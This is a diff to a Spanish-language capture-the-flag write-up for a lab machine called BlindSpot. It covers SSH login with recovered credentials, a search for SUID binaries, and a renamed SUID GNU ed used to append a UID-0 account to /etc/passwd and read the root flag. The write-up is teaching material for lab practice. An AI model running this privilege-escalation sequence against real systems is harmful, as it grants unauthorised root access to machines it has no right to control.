@@ -183,20 +183,167 @@ curl -s http://10.20.2.19/ | tail -c +17 | sed 's/\xe2\x80\x8b/0/g; s/\xe2\x80\x
 flag{1nv151b13:invisible}
 ```
 
+## 3. Acceso
+
 Esto sugiere una tupla de `usuario:contraseña` y si recordamos esta abierto el puerto 22 con `ssh`.
 
 ```bash
-ssh 1nv151b13@10.20.2.19
+ssh 1nv151b13@10.20.2.19 # passwd: invisible
 ```
 
 ```text
               _                          
-__      _____| | ___ ___  _ __ ___   ___ 
-\ \ /\ / / _ \ |/ __/ _ \| '_ ` _ \ / _ \
+__      _____| | ___ ___  _ __  ___  ___ 
+\ \ /\ / / _ \ |/ __/ _ \| '_ \/ _  / _ \
  \ V  V /  __/ | (_| (_) | | | | | |  __/
   \_/\_/ \___|_|\___\___/|_| |_| |_|\___|
 
 1nv151b13@BlindSpot:~$
 ```
 
+Ya teniendo el acceo listamos el contenido dela carpeta para ver que encontramos.
+
+```bash
+ls -la
+```
+
+```text
+total 12
+drwxr-sr-x    2 1nv151b13 1nv151b13      4096 May 17  2026 .
+drwxr-xr-x    3 root     root          4096 May 17  2026 ..
+-rw-r--r--    1 root     1nv151b13        44 May 17  2026 user.txt
+```
+
+Aqui tenemos un archivo que puede ser de interes: <mark>user.txt</mark>
+
+## 4. Escalada de privilegios.
+
+Ahora veamos como podemos escalar privilegios, para ello podemos buscar archivos con SUID, que podamos aprovechar.
+
+```bash
+find / -perm -4000 -type f 2>/dev/null
+```
+
+```text
+/bin/umount
+/bin/bbsuid
+/bin/mount
+/usr/bin/ 
+/usr/bin/expiry
+/usr/bin/chsh
+/usr/bin/chage
+/usr/bin/passwd
+/usr/bin/gpasswd
+/usr/bin/sudo
+/usr/bin/chfn
+```
+
+En esta salida podemos ver algo peculiar, en la ruta `/usr/bin/ `, pareciera que no hay nada, pero sera que de verdad no hay binario. Ejecutemos ls con la opcion
+`Q` para ver que obtenemos.
+
+```bash
+ls -laQ /usr/bin/
+```
+
+```text
+total 10172
+-rwsr-xr-x    1 root     root         51504 May 17  2026 " "
+-rwxr-xr-x    1 root     root         51504 May 17  2026 " ⁣"
+drwxr-xr-x    2 root     root         12288 May 17  2026 "."
+drwxr-xr-x    9 root     root          4096 May 17  2026 ".."
+lrwxrwxrwx    1 root     root            12 Jun  3  2025 "[" -> "/bin/busybox"
+lrwxrwxrwx    1 root     root            12 Jun  3  2025 "[[" -> "/bin/busybox"
+...
+```
+
+Podemos ver como en `/usr/bin` se encuentra el binario con SUID que buscamos y tiene como nombre un espacio en blanco, en la primer linea de la salida de `ls`.
+Ya sabemos que el archivo existe, ahora toca identificar quien es.
+
+```bash
+'/usr/bin/ ' --version
+```
+
+```text
+GNU ed 1.22.5
+Copyright (C) 1994 Andrew L. Moore.
+Copyright (C) 2026 Antonio Diaz Diaz.
+License GPLv2+: GNU GPL version 2 or later <http://gnu.org/licenses/gpl.html>
+This is free software: you are free to change and redistribute it.
+There is NO WARRANTY, to the extent permitted by law.
+```
+
+Podemos verificar que el binario en cuestion es `ed` en su version 1.22.5. Si revisamos la pagina de `GTFOBins`, veremos que podemos escribir cualquier archivo
+sin necesidad de contraseña de `root`, con esto en cuenta modificarfemos el archivo `/etc/passwd`, para crear un usuario root y escalar privilegios.
+
+Primero creamos una contraseña cifrada con el algoritmo que necesita el archivo `passwd`, en nuestra maquina atacante.
+
+```bash
+openssl passwd -1 'P4sswd!'
+```
+
+```text
+$1$fSELEEra$oXN73Mj6t88lk4jTRkThM.
+```
+
+Ahora que ya tenemos la contraseña cifrada ejecutamos el binario para crear el usuario de forma manual.
+
+```bash
+'/usr/bin/ ' /etc/passwd
+```
+
+```text
+a
+pwned:$1$fSELEEra$oXN73Mj6t88lk4jTRkThM.:0:0::/root:/bin/bash
+.
+w
+q
+```
+
+1. `a (append)` → entra en modo inserción de texto; todo lo que escribas se añade después de la línea actual (al abrir un archivo, la línea actual es la última).
+2. La línea del usuario → los 7 campos de `/etc/passwd` separados por `::`
+
+	| Campo | Valor | Significado |
+	|---|---|---|
+	| 1 | `pwned` | nombre de usuario |
+	| 2 | `$1$...` | hash de la contraseña |
+	| 3 | `0` | **UID 0 = root** (esto es lo que da poder total) |
+	| 4 | `0` | GID |
+	| 5 | *(vacío)* | GECOS/comentario |
+	| 6 | `/root` | home |
+	| 7 | `/bin/bash` | shell al iniciar sesión |
+
+3. `. (un punto solo)` → cierra el modo inserción y vuelve al modo de comandos. Sin este paso seguirías escribiendo texto dentro del buffer.
+4. `w (write)` → guarda el buffer en /etc/passwd (aquí es donde el SUID hace la magia: la escritura se hace como root).
+5. `q (quit)` → sale de ed.
+
+Verificamos que se haya escrito con exito.
+
+```bash
+tail -1 /etc/passwd
+```
+
+```text
+pwned:$1$fSELEEra$oXN73Mj6t88lk4jTRkThM.:0:0::/root:/bin/bash
+```
+
+Cambiamos de usuario
+
+```bash
+su pwned # contraseña: P4sswd!
+```
+
+Verificamos que ya seamos `root`
+
+```bash
+whoami
+root
+```
+
+Leemos el archivo quenos interesa.
+
+```bash
+cat /root/root.txt
+```
+
+Obtenemos la segunda parte del botin...
 
